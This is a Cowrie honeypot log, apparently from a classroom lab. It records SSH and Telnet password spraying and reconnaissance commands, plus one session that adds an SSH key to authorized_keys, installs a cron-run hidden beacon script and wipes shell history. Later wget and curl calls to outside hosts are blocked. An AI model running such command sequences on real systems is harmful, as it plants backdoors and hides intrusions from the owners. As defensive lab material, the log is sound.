@@ -1,0 +1,292 @@
+2026-12-14T11:56:52.567464Z [ssh,bb65d78ea3bd,192.168.239.10] New connection: 192.168.239.10:34606 (192.168.239.20:2222) [session: bb65d78ea3bd]
+2026-12-14T11:56:52.576653Z [ssh,bb65d78ea3bd,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:56:52.584934Z [ssh,bb65d78ea3bd,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:56:54.525874Z [HoneyPotSSHTransport,5,192.168.239.10] connection lost
+2026-12-14T11:56:54.526372Z [ssh,bb65d78ea3bd,192.168.239.10] Connection lost after 1953 milliseconds
+2026-12-14T11:57:05.677000Z [ssh,7cd4b69015bc,192.168.239.10] New connection: 192.168.239.10:38498 (192.168.239.20:2222) [session: 7cd4b69015bc]
+2026-12-14T11:57:05.678113Z [ssh,7cd4b69015bc,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:57:05.681071Z [ssh,7cd4b69015bc,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:57:06.098423Z [ssh,7cd4b69015bc,192.168.239.10] login attempt [labuser/LabWrong-01] failed
+2026-12-14T11:57:07.507553Z [ssh,7cd4b69015bc,192.168.239.10] login attempt [labuser/LabWrong-02] failed
+2026-12-14T11:57:08.916842Z [ssh,7cd4b69015bc,192.168.239.10] login attempt [labuser/LabWrong-03] failed
+2026-12-14T11:57:09.924716Z [HoneyPotSSHTransport,6,192.168.239.10] connection lost
+2026-12-14T11:57:09.925503Z [ssh,7cd4b69015bc,192.168.239.10] Connection lost after 4247 milliseconds
+2026-12-14T11:57:11.950001Z [ssh,9f9c579fca47,192.168.239.10] New connection: 192.168.239.10:40290 (192.168.239.20:2222) [session: 9f9c579fca47]
+2026-12-14T11:57:11.951138Z [ssh,9f9c579fca47,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:57:11.953475Z [ssh,9f9c579fca47,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:57:12.368047Z [ssh,9f9c579fca47,192.168.239.10] login attempt [labuser/LabWrong-04] failed
+2026-12-14T11:57:13.777257Z [ssh,9f9c579fca47,192.168.239.10] login attempt [labuser/LabWrong-05] failed
+2026-12-14T11:57:15.185792Z [ssh,9f9c579fca47,192.168.239.10] login attempt [labuser/LabOnly-2026] succeeded
+2026-12-14T11:57:15.186989Z [HoneyPotSSHTransport,7,192.168.239.10] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-14T11:57:15.192311Z [HoneyPotSSHTransport,7,192.168.239.10] channel open
+2026-12-14T11:57:15.196111Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,7,192.168.239.10] Handling pty request: b'' (0, 0, 0, 0)
+2026-12-14T11:57:15.792436Z [ssh,9f9c579fca47,192.168.239.10] Terminal Size: 0 0
+2026-12-14T11:57:15.793366Z [ssh,9f9c579fca47,192.168.239.10] request_env: LANG=en_US.UTF-8
+2026-12-14T11:57:15.793571Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,7,192.168.239.10] requesting shell
+2026-12-14T11:57:17.204522Z [ssh,9f9c579fca47,192.168.239.10] CMD: exit
+2026-12-14T11:57:17.208087Z [HoneyPotSSHTransport,7,192.168.239.10] Command found: exit 
+2026-12-14T11:57:17.208530Z [HoneyPotSSHTransport,7,192.168.239.10] exitCode: 0
+2026-12-14T11:57:17.209271Z [ssh,9f9c579fca47,192.168.239.10] Closing TTY Log: var/lib/cowrie/tty/2638f1c1c2018567a46a4cae049dd90db2d468e1538d60d328f2707d071f73c5 after 1415 milliseconds
+2026-12-14T11:57:17.209391Z [HoneyPotSSHTransport,7,192.168.239.10] sending close 0
+2026-12-14T11:57:17.211577Z [HoneyPotSSHTransport,7,192.168.239.10] remote close
+2026-12-14T11:57:17.212153Z [HoneyPotSSHTransport,7,192.168.239.10] Got remote error, code 11 reason: b'disconnected by user'
+2026-12-14T11:57:17.212590Z [HoneyPotSSHTransport,7,192.168.239.10] avatar labuser logging out
+2026-12-14T11:57:17.212675Z [HoneyPotSSHTransport,7,192.168.239.10] connection lost
+2026-12-14T11:57:17.213188Z [ssh,9f9c579fca47,192.168.239.10] Connection lost after 5263 milliseconds
+2026-12-14T11:57:49.552935Z [ssh,364dcc60c6f9,192.168.239.10] New connection: 192.168.239.10:34762 (192.168.239.20:2222) [session: 364dcc60c6f9]
+2026-12-14T11:57:49.553766Z [ssh,364dcc60c6f9,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:57:49.556307Z [ssh,364dcc60c6f9,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:57:49.970035Z [ssh,364dcc60c6f9,192.168.239.10] login attempt [admin/LabSpray-2026] failed
+2026-12-14T11:57:50.975344Z [HoneyPotSSHTransport,8,192.168.239.10] connection lost
+2026-12-14T11:57:50.975738Z [ssh,364dcc60c6f9,192.168.239.10] Connection lost after 1422 milliseconds
+2026-12-14T11:57:53.003067Z [ssh,0134156787f6,192.168.239.10] New connection: 192.168.239.10:60774 (192.168.239.20:2222) [session: 0134156787f6]
+2026-12-14T11:57:53.003815Z [ssh,0134156787f6,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:57:53.006773Z [ssh,0134156787f6,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:57:53.421029Z [ssh,0134156787f6,192.168.239.10] login attempt [root/LabSpray-2026] failed
+2026-12-14T11:57:54.424786Z [HoneyPotSSHTransport,9,192.168.239.10] connection lost
+2026-12-14T11:57:54.425377Z [ssh,0134156787f6,192.168.239.10] Connection lost after 1422 milliseconds
+2026-12-14T11:57:56.449549Z [ssh,75114b8bb1e2,192.168.239.10] New connection: 192.168.239.10:60778 (192.168.239.20:2222) [session: 75114b8bb1e2]
+2026-12-14T11:57:56.451726Z [ssh,75114b8bb1e2,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:57:56.452848Z [ssh,75114b8bb1e2,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:57:56.866346Z [ssh,75114b8bb1e2,192.168.239.10] login attempt [user/LabSpray-2026] failed
+2026-12-14T11:57:57.870649Z [HoneyPotSSHTransport,10,192.168.239.10] connection lost
+2026-12-14T11:57:57.871206Z [ssh,75114b8bb1e2,192.168.239.10] Connection lost after 1421 milliseconds
+2026-12-14T11:57:59.896774Z [ssh,9442e453b716,192.168.239.10] New connection: 192.168.239.10:60782 (192.168.239.20:2222) [session: 9442e453b716]
+2026-12-14T11:57:59.898657Z [ssh,9442e453b716,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:57:59.899910Z [ssh,9442e453b716,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:58:00.313652Z [ssh,9442e453b716,192.168.239.10] login attempt [oracle/LabSpray-2026] failed
+2026-12-14T11:58:01.318016Z [HoneyPotSSHTransport,11,192.168.239.10] connection lost
+2026-12-14T11:58:01.318590Z [ssh,9442e453b716,192.168.239.10] Connection lost after 1421 milliseconds
+2026-12-14T11:58:12.478425Z [ssh,3256135249b8,192.168.239.10] New connection: 192.168.239.10:47924 (192.168.239.20:2222) [session: 3256135249b8]
+2026-12-14T11:58:12.480213Z [ssh,3256135249b8,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:58:12.481775Z [ssh,3256135249b8,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:58:12.895720Z [ssh,3256135249b8,192.168.239.10] login attempt [labuser/LabOnly-2026] succeeded
+2026-12-14T11:58:12.896099Z [HoneyPotSSHTransport,12,192.168.239.10] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-14T11:58:12.897722Z [HoneyPotSSHTransport,12,192.168.239.10] channel open
+2026-12-14T11:58:12.900712Z [ssh,3256135249b8,192.168.239.10] request_env: LANG=en_US.UTF-8
+2026-12-14T11:58:12.901207Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,12,192.168.239.10] Executing command "b'whoami; uname -a; hostname; id'"
+2026-12-14T11:58:12.992550Z [ssh,3256135249b8,192.168.239.10] CMD: whoami; uname -a; hostname; id
+2026-12-14T11:58:12.999692Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,12,192.168.239.10] Command found: whoami 
+2026-12-14T11:58:13.000351Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,12,192.168.239.10] Command found: uname -a
+2026-12-14T11:58:13.000768Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,12,192.168.239.10] Command found: hostname 
+2026-12-14T11:58:13.001208Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,12,192.168.239.10] Command found: id 
+2026-12-14T11:58:13.001550Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,12,192.168.239.10] exitCode: 0
+2026-12-14T11:58:13.001683Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,12,192.168.239.10] sending close 0
+2026-12-14T11:58:13.003869Z [HoneyPotSSHTransport,12,192.168.239.10] remote close
+2026-12-14T11:58:13.004752Z [ssh,3256135249b8,192.168.239.10] Closing TTY Log: var/lib/cowrie/tty/6a14caa12495c3e5b2b126700c82fbde385e97be1e29a9edbe000d95ca83aa9b after 14 milliseconds
+2026-12-14T11:58:13.004873Z [HoneyPotSSHTransport,12,192.168.239.10] Got remote error, code 11 reason: b'disconnected by user'
+2026-12-14T11:58:13.005438Z [HoneyPotSSHTransport,12,192.168.239.10] avatar labuser logging out
+2026-12-14T11:58:13.005673Z [HoneyPotSSHTransport,12,192.168.239.10] connection lost
+2026-12-14T11:58:13.005846Z [ssh,3256135249b8,192.168.239.10] Connection lost after 527 milliseconds
+2026-12-14T11:58:24.168277Z [ssh,e6d96a24f14a,192.168.239.10] New connection: 192.168.239.10:59610 (192.168.239.20:2222) [session: e6d96a24f14a]
+2026-12-14T11:58:24.170420Z [ssh,e6d96a24f14a,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:58:24.172191Z [ssh,e6d96a24f14a,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:58:24.586313Z [ssh,e6d96a24f14a,192.168.239.10] login attempt [labuser/LabOnly-2026] succeeded
+2026-12-14T11:58:24.586453Z [HoneyPotSSHTransport,13,192.168.239.10] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-14T11:58:24.588991Z [HoneyPotSSHTransport,13,192.168.239.10] channel open
+2026-12-14T11:58:24.591936Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,13,192.168.239.10] Handling pty request: b'' (0, 0, 0, 0)
+2026-12-14T11:58:24.759336Z [ssh,e6d96a24f14a,192.168.239.10] Terminal Size: 0 0
+2026-12-14T11:58:24.759674Z [ssh,e6d96a24f14a,192.168.239.10] request_env: LANG=en_US.UTF-8
+2026-12-14T11:58:24.759923Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,13,192.168.239.10] requesting shell
+2026-12-14T11:58:26.167749Z [ssh,e6d96a24f14a,192.168.239.10] CMD: whoami
+2026-12-14T11:58:26.169781Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: whoami 
+2026-12-14T11:58:27.590150Z [ssh,e6d96a24f14a,192.168.239.10] CMD: id
+2026-12-14T11:58:27.592216Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: id 
+2026-12-14T11:58:29.004148Z [ssh,e6d96a24f14a,192.168.239.10] CMD: uname -a
+2026-12-14T11:58:29.007456Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: uname -a
+2026-12-14T11:58:30.429364Z [ssh,e6d96a24f14a,192.168.239.10] CMD: pwd
+2026-12-14T11:58:30.431651Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: pwd 
+2026-12-14T11:58:31.853744Z [ssh,e6d96a24f14a,192.168.239.10] CMD: ls -la
+2026-12-14T11:58:31.856606Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: ls -la
+2026-12-14T11:58:33.267817Z [ssh,e6d96a24f14a,192.168.239.10] CMD: cat /etc/passwd
+2026-12-14T11:58:33.270412Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: cat /etc/passwd
+2026-12-14T11:58:34.690569Z [ssh,e6d96a24f14a,192.168.239.10] CMD: ps aux
+2026-12-14T11:58:34.693297Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: ps aux
+2026-12-14T11:58:36.132592Z [ssh,e6d96a24f14a,192.168.239.10] CMD: ifconfig
+2026-12-14T11:58:36.135253Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: ifconfig 
+2026-12-14T11:58:37.561142Z [ssh,e6d96a24f14a,192.168.239.10] CMD: ssh -V
+2026-12-14T11:58:37.563814Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: ssh -V
+2026-12-14T11:58:38.989422Z [ssh,e6d96a24f14a,192.168.239.10] CMD: nt140_cmd_khong_ton_tai
+2026-12-14T11:58:38.992353Z [ssh,e6d96a24f14a,192.168.239.10] Command not found: nt140_cmd_khong_ton_tai 
+2026-12-14T11:58:40.412867Z [ssh,e6d96a24f14a,192.168.239.10] CMD: exit
+2026-12-14T11:58:40.415140Z [HoneyPotSSHTransport,13,192.168.239.10] Command found: exit 
+2026-12-14T11:58:40.415478Z [HoneyPotSSHTransport,13,192.168.239.10] exitCode: 127
+2026-12-14T11:58:40.416302Z [ssh,e6d96a24f14a,192.168.239.10] Closing TTY Log: var/lib/cowrie/tty/3003106954f04d4ac39c0e481897b7998c023070c919157cfd98e524739fe39b after 15656 milliseconds
+2026-12-14T11:58:40.416393Z [HoneyPotSSHTransport,13,192.168.239.10] sending close 0
+2026-12-14T11:58:40.418385Z [HoneyPotSSHTransport,13,192.168.239.10] remote close
+2026-12-14T11:58:40.418499Z [HoneyPotSSHTransport,13,192.168.239.10] Got remote error, code 11 reason: b'disconnected by user'
+2026-12-14T11:58:40.418932Z [HoneyPotSSHTransport,13,192.168.239.10] avatar labuser logging out
+2026-12-14T11:58:40.419012Z [HoneyPotSSHTransport,13,192.168.239.10] connection lost
+2026-12-14T11:58:40.419179Z [ssh,e6d96a24f14a,192.168.239.10] Connection lost after 16251 milliseconds
+2026-12-14T11:58:51.572408Z [ssh,0d660e27e81b,192.168.239.10] New connection: 192.168.239.10:59572 (192.168.239.20:2222) [session: 0d660e27e81b]
+2026-12-14T11:58:51.573231Z [ssh,0d660e27e81b,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T11:58:51.575678Z [ssh,0d660e27e81b,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T11:58:51.990580Z [ssh,0d660e27e81b,192.168.239.10] login attempt [labuser/LabOnly-2026] succeeded
+2026-12-14T11:58:51.990718Z [HoneyPotSSHTransport,14,192.168.239.10] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-14T11:58:51.992813Z [HoneyPotSSHTransport,14,192.168.239.10] channel open
+2026-12-14T11:58:51.995709Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,14,192.168.239.10] Handling pty request: b'' (0, 0, 0, 0)
+2026-12-14T11:58:52.123467Z [ssh,0d660e27e81b,192.168.239.10] Terminal Size: 0 0
+2026-12-14T11:58:52.124157Z [ssh,0d660e27e81b,192.168.239.10] request_env: LANG=en_US.UTF-8
+2026-12-14T11:58:52.124300Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,14,192.168.239.10] requesting shell
+2026-12-14T11:58:53.534387Z [ssh,0d660e27e81b,192.168.239.10] CMD: mkdir -p .ssh
+2026-12-14T11:58:53.537700Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: mkdir -p .ssh
+2026-12-14T11:58:54.964801Z [ssh,0d660e27e81b,192.168.239.10] CMD: echo 'ssh-ed25519 AAAA-LAB-FAKE-KEY-KHONG-PHAI-KHOA-THAT lab-attacker@nt140' >> .ssh/authorized_keys
+2026-12-14T11:58:54.969198Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: echo ssh-ed25519 AAAA-LAB-FAKE-KEY-KHONG-PHAI-KHOA-THAT lab-attacker@nt140
+2026-12-14T11:58:56.401253Z [ssh,0d660e27e81b,192.168.239.10] CMD: cat .ssh/authorized_keys
+2026-12-14T11:58:56.404303Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: cat .ssh/authorized_keys
+2026-12-14T11:58:57.831477Z [ssh,0d660e27e81b,192.168.239.10] CMD: echo '*/5 * * * * /tmp/.lab_fake_beacon.sh # lab-gia' | crontab -
+2026-12-14T11:58:57.836365Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: echo */5 * * * * /tmp/.lab_fake_beacon.sh # lab-gia
+2026-12-14T11:58:57.836844Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: crontab -
+2026-12-14T11:58:59.245394Z [ssh,0d660e27e81b,192.168.239.10] CMD: crontab -l
+2026-12-14T11:58:59.248124Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: crontab -l
+2026-12-14T11:59:00.666642Z [ssh,0d660e27e81b,192.168.239.10] CMD: history -c
+2026-12-14T11:59:00.669914Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: history -c
+2026-12-14T11:59:02.093035Z [ssh,0d660e27e81b,192.168.239.10] CMD: rm -f .bash_history
+2026-12-14T11:59:02.096825Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: rm -f .bash_history
+2026-12-14T11:59:03.516429Z [ssh,0d660e27e81b,192.168.239.10] CMD: exit
+2026-12-14T11:59:03.518524Z [HoneyPotSSHTransport,14,192.168.239.10] Command found: exit 
+2026-12-14T11:59:03.518959Z [HoneyPotSSHTransport,14,192.168.239.10] exitCode: 0
+2026-12-14T11:59:03.519413Z [ssh,0d660e27e81b,192.168.239.10] Saved redir contents with SHA-256 f03e36aab0cfe7b032621bd9488b434a049fd1c87cd6be6ed837cf012afed553 to var/lib/cowrie/downloads/f03e36aab0cfe7b032621bd9488b434a049fd1c87cd6be6ed837cf012afed553
+2026-12-14T11:59:03.520149Z [ssh,0d660e27e81b,192.168.239.10] Closing TTY Log: var/lib/cowrie/tty/de14483d3cd2c6ace2d3b74269830ca039208789532dbff7dd21fe880bcc5b08 after 11396 milliseconds
+2026-12-14T11:59:03.520236Z [HoneyPotSSHTransport,14,192.168.239.10] sending close 0
+2026-12-14T11:59:03.522170Z [HoneyPotSSHTransport,14,192.168.239.10] remote close
+2026-12-14T11:59:03.522276Z [HoneyPotSSHTransport,14,192.168.239.10] Got remote error, code 11 reason: b'disconnected by user'
+2026-12-14T11:59:03.523066Z [HoneyPotSSHTransport,14,192.168.239.10] avatar labuser logging out
+2026-12-14T11:59:03.523148Z [HoneyPotSSHTransport,14,192.168.239.10] connection lost
+2026-12-14T11:59:03.523320Z [ssh,0d660e27e81b,192.168.239.10] Connection lost after 11951 milliseconds
+2026-12-14T11:59:14.660404Z [telnet,94f011eaab8d,192.168.239.10] New connection: 192.168.239.10:50826 (192.168.239.20:2223) [session: 94f011eaab8d]
+2026-12-14T11:59:14.662026Z [telnet,94f011eaab8d,192.168.239.10] Telnet WONT NAWS
+2026-12-14T11:59:15.367366Z [telnet,94f011eaab8d,192.168.239.10] Telnet DONT ECHO
+2026-12-14T11:59:16.070721Z [telnet,94f011eaab8d,192.168.239.10] login attempt [root/LabIoT-admin] failed
+2026-12-14T11:59:16.071071Z [CowrieTelnetTransport,1,192.168.239.10] state changed and new state returned
+2026-12-14T11:59:17.479549Z [telnet,94f011eaab8d,192.168.239.10] login attempt [admin/LabIoT-1234] failed
+2026-12-14T11:59:17.479907Z [CowrieTelnetTransport,1,192.168.239.10] state changed and new state returned
+2026-12-14T11:59:18.889320Z [telnet,94f011eaab8d,192.168.239.10] login attempt [labuser/LabOnly-2026] succeeded
+2026-12-14T11:59:18.889500Z [CowrieTelnetTransport,1,192.168.239.10] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-14T11:59:18.891813Z [CowrieTelnetTransport,1,192.168.239.10] state changed and new state returned
+2026-12-14T11:59:18.893290Z [telnet,94f011eaab8d,192.168.239.10] Telnet DONT SGA
+2026-12-14T11:59:19.801051Z [telnet,94f011eaab8d,192.168.239.10] CMD: cat /proc/cpuinfo
+2026-12-14T11:59:19.803866Z [CowrieTelnetTransport,1,192.168.239.10] Command found: cat /proc/cpuinfo
+2026-12-14T11:59:20.719659Z [telnet,94f011eaab8d,192.168.239.10] CMD: uname -a
+2026-12-14T11:59:20.722561Z [CowrieTelnetTransport,1,192.168.239.10] Command found: uname -a
+2026-12-14T11:59:21.629506Z [telnet,94f011eaab8d,192.168.239.10] CMD: exit
+2026-12-14T11:59:21.631872Z [CowrieTelnetTransport,1,192.168.239.10] Command found: exit 
+2026-12-14T11:59:21.632492Z [CowrieTelnetTransport,1,192.168.239.10] Process ended with exit code 0. Telnet session disconnected
+2026-12-14T11:59:21.634383Z [telnet,94f011eaab8d,192.168.239.10] Closing TTY Log: var/lib/cowrie/tty/4de557bad84b0a47eccd1b5cef543115fa9b0dd887d5c104ea6e200366209bf0 after 2744 milliseconds
+2026-12-14T11:59:21.635025Z [telnet,94f011eaab8d,192.168.239.10] Connection lost after 6975 milliseconds
+2026-12-14T12:00:04.329299Z [telnet,1f890df719d8,192.168.239.1] New connection: 192.168.239.1:64080 (192.168.239.20:2223) [session: 1f890df719d8]
+2026-12-14T12:00:04.352501Z [telnet,1f890df719d8,192.168.239.1] Telnet WONT NAWS
+2026-12-14T12:00:05.068467Z [telnet,1f890df719d8,192.168.239.1] Telnet DONT ECHO
+2026-12-14T12:00:05.772048Z [telnet,1f890df719d8,192.168.239.1] login attempt [labuser/TelnetWrong-01] failed
+2026-12-14T12:00:05.772206Z [CowrieTelnetTransport,2,192.168.239.1] state changed and new state returned
+2026-12-14T12:00:07.206109Z [telnet,1f890df719d8,192.168.239.1] login attempt [labuser/TelnetWrong-02] failed
+2026-12-14T12:00:07.206264Z [CowrieTelnetTransport,2,192.168.239.1] state changed and new state returned
+2026-12-14T12:00:08.623679Z [telnet,1f890df719d8,192.168.239.1] login attempt [labuser/LabOnly-2026] succeeded
+2026-12-14T12:00:08.623824Z [CowrieTelnetTransport,2,192.168.239.1] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-14T12:00:08.625786Z [CowrieTelnetTransport,2,192.168.239.1] state changed and new state returned
+2026-12-14T12:00:08.626673Z [telnet,1f890df719d8,192.168.239.1] Telnet DONT SGA
+2026-12-14T12:00:10.342749Z [telnet,1f890df719d8,192.168.239.1] CMD: whoami
+2026-12-14T12:00:10.345273Z [CowrieTelnetTransport,2,192.168.239.1] Command found: whoami 
+2026-12-14T12:00:12.063161Z [telnet,1f890df719d8,192.168.239.1] CMD: uname -a
+2026-12-14T12:00:12.066396Z [CowrieTelnetTransport,2,192.168.239.1] Command found: uname -a
+2026-12-14T12:00:13.786177Z [telnet,1f890df719d8,192.168.239.1] CMD: exit
+2026-12-14T12:00:13.788222Z [CowrieTelnetTransport,2,192.168.239.1] Command found: exit 
+2026-12-14T12:00:13.788502Z [CowrieTelnetTransport,2,192.168.239.1] Process ended with exit code 0. Telnet session disconnected
+2026-12-14T12:00:13.790404Z [telnet,1f890df719d8,192.168.239.1] Closing TTY Log: var/lib/cowrie/tty/b4db350202e20511fc36b329591a0bf0d6417b057336500b22cb8ad3eec527ef after 5166 milliseconds
+2026-12-14T12:00:13.791012Z [telnet,1f890df719d8,192.168.239.1] Connection lost after 9462 milliseconds
+2026-12-14T12:00:25.021286Z [ssh,c253903c60fa,192.168.239.1] New connection: 192.168.239.1:64084 (192.168.239.20:2222) [session: c253903c60fa]
+2026-12-14T12:00:25.021667Z [ssh,c253903c60fa,192.168.239.1] Remote SSH version: SSH-2.0-OpenSSH_10.5
+2026-12-14T12:00:25.023517Z [ssh,c253903c60fa,192.168.239.1] SSH client hassh fingerprint: eeca2460550b9ded084ecf2f70a75356
+2026-12-14T12:00:26.694020Z [HoneyPotSSHTransport,15,192.168.239.1] connection lost
+2026-12-14T12:00:26.694291Z [ssh,c253903c60fa,192.168.239.1] Connection lost after 1673 milliseconds
+2026-12-14T12:01:05.335239Z [ssh,c9ba98f0954e,192.168.239.1] New connection: 192.168.239.1:54035 (192.168.239.20:2222) [session: c9ba98f0954e]
+2026-12-14T12:01:05.335640Z [ssh,c9ba98f0954e,192.168.239.1] Remote SSH version: SSH-2.0-OpenSSH_10.5
+2026-12-14T12:01:05.338480Z [ssh,c9ba98f0954e,192.168.239.1] SSH client hassh fingerprint: eeca2460550b9ded084ecf2f70a75356
+2026-12-14T12:01:07.028283Z [HoneyPotSSHTransport,16,192.168.239.1] connection lost
+2026-12-14T12:01:07.028813Z [ssh,c9ba98f0954e,192.168.239.1] Connection lost after 1693 milliseconds
+2026-12-14T12:02:03.726642Z [ssh,74cc06546da7,192.168.239.10] New connection: 192.168.239.10:57448 (192.168.239.20:2222) [session: 74cc06546da7]
+2026-12-14T12:02:03.728236Z [ssh,74cc06546da7,192.168.239.10] Remote SSH version: SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+2026-12-14T12:02:03.730123Z [ssh,74cc06546da7,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+2026-12-14T12:02:06.754466Z [ssh,74cc06546da7,192.168.239.10] login attempt [labuser/LabOnly-2026] succeeded
+2026-12-14T12:02:06.754605Z [HoneyPotSSHTransport,17,192.168.239.10] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-14T12:02:06.756916Z [HoneyPotSSHTransport,17,192.168.239.10] channel open
+2026-12-14T12:02:06.759368Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,17,192.168.239.10] Handling pty request: b'' (0, 0, 0, 0)
+2026-12-14T12:02:06.850175Z [ssh,74cc06546da7,192.168.239.10] Terminal Size: 0 0
+2026-12-14T12:02:06.850887Z [ssh,74cc06546da7,192.168.239.10] request_env: LANG=en_US.UTF-8
+2026-12-14T12:02:06.851084Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,17,192.168.239.10] requesting shell
+2026-12-14T12:02:09.873946Z [ssh,74cc06546da7,192.168.239.10] CMD: wget http://example.com
+2026-12-14T12:02:09.877533Z [HoneyPotSSHTransport,17,192.168.239.10] Command found: wget http://example.com
+2026-12-14T12:02:09.879392Z [HoneyPotSSHTransport,17,192.168.239.10] b'/etc/resolv.conf' changed, reparsing
+2026-12-14T12:02:09.879593Z [HoneyPotSSHTransport,17,192.168.239.10] Resolver added ('127.0.0.53', 53) to server list
+2026-12-14T12:02:09.887677Z [HoneyPotSSHTransport,17,192.168.239.10] DNSDatagramProtocol starting on 7280
+2026-12-14T12:02:09.887974Z [HoneyPotSSHTransport,17,192.168.239.10] Starting protocol <twisted.names.dns.DNSDatagramProtocol object at 0x781c96ac9f70>
+2026-12-14T12:02:09.889532Z [DNSDatagramProtocol (UDP)] DNS lookup failed for 'example.com': <Message id=5836 rCode=2 maxSize=0 flags=answer,auth,recDes,recAv queries=[Query(b'example.com', 1, 1)]>
+2026-12-14T12:02:09.890250Z [DNSDatagramProtocol (UDP)] Attempt to access blocked network address
+2026-12-14T12:02:09.891601Z [-] (UDP Port 7280 Closed)
+2026-12-14T12:02:09.891738Z [-] Stopping protocol <twisted.names.dns.DNSDatagramProtocol object at 0x781c96ac9f70>
+2026-12-14T12:02:21.949625Z [ssh,74cc06546da7,192.168.239.10] CMD: curl http://1.1.1.1
+2026-12-14T12:02:21.952830Z [HoneyPotSSHTransport,17,192.168.239.10] Command found: curl http://1.1.1.1
+2026-12-14T12:02:21.962439Z [twisted.web.client._HTTP11ClientFactory#info] Starting factory _HTTP11ClientFactory(<function HTTPConnectionPool._newConnection.<locals>.quiescentCallback at 0x781c974ffb00>, <HostnameEndpoint 1.1.1.1:80>)
+2026-12-14T12:02:21.963431Z [twisted.web.client._HTTP11ClientFactory#info] Stopping factory _HTTP11ClientFactory(<function HTTPConnectionPool._newConnection.<locals>.quiescentCallback at 0x781c974ffb00>, <HostnameEndpoint 1.1.1.1:80>)
+2026-12-14T12:02:22.264483Z [ssh,74cc06546da7,192.168.239.10] Attempt to download file(s) from URL (http://1.1.1.1) failed
+2026-12-14T12:02:22.264616Z [cowrie.commands.curl.Command_curl#critical] Unhandled curl error
+	Traceback (most recent call last):
+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/twisted/internet/defer.py", line 1831, in _inlineCallbacks
+	    result = context.run(
+	  File "/home/cowrie/cowrie-env/lib/python3.12/site-packages/twisted/python/failure.py", line 467, in throwExceptionIntoGenerator
+	    return g.throw(self.value.with_traceback(self.tb))
